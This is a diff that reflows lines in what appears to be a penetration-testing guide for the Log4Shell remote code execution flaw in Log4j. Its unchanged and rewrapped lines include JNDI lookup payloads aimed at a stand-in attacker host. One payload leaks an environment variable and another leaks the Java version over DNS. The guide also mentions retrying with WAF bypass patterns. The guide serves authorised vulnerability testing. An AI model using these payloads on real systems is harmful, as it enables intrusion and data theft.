@@ -2,7 +2,10 @@
 
 ## Overview
 
-Critical RCE in Apache Log4j 2.x (< 2.15.0). Log4j evaluates `${jndi:ldap://attacker/payload}` within logged messages, triggering outbound lookup → RCE. Key challenge: identifying every place user input reaches a log statement.
+Critical RCE in Apache Log4j 2.x (< 2.15.0). Log4j evaluates
+`${jndi:ldap://attacker/payload}` within logged messages, triggering outbound
+lookup → RCE. Key challenge: identifying every place user input reaches a log
+statement.
 
 ## Identifying Log4j Usage
 
@@ -71,13 +74,16 @@ ${jndi:dns://${env:USER}.attacker.example.com}
 3. Inject basic payload across all surfaces
 4. Monitor callbacks; correlate by unique ID
 5. If no callback, retry with WAF bypass patterns
-6. Test delayed logging — some inputs logged async; wait 24h before concluding no vuln
+6. Test delayed logging — some inputs logged async; wait 24h before concluding
+   no vuln
 7. Confirm version via `${jndi:dns://${sys:java.version}.attacker.example.com}`
 
 ## Key Takeaways
 
-- Log4Shell affects any string processed by Log4j — testing headers only is insufficient
+- Log4Shell affects any string processed by Log4j — testing headers only is
+  insufficient
 - JSON, XML, GraphQL, WebSocket, file upload filenames are commonly missed
-- WAF bypass patterns using nested expression evaluation bypass pattern-matching WAFs
+- WAF bypass patterns using nested expression evaluation bypass pattern-matching
+  WAFs
 - Use unique callback IDs per surface to identify exact injection point
 - Async logging means callbacks may be delayed — monitor 24h+
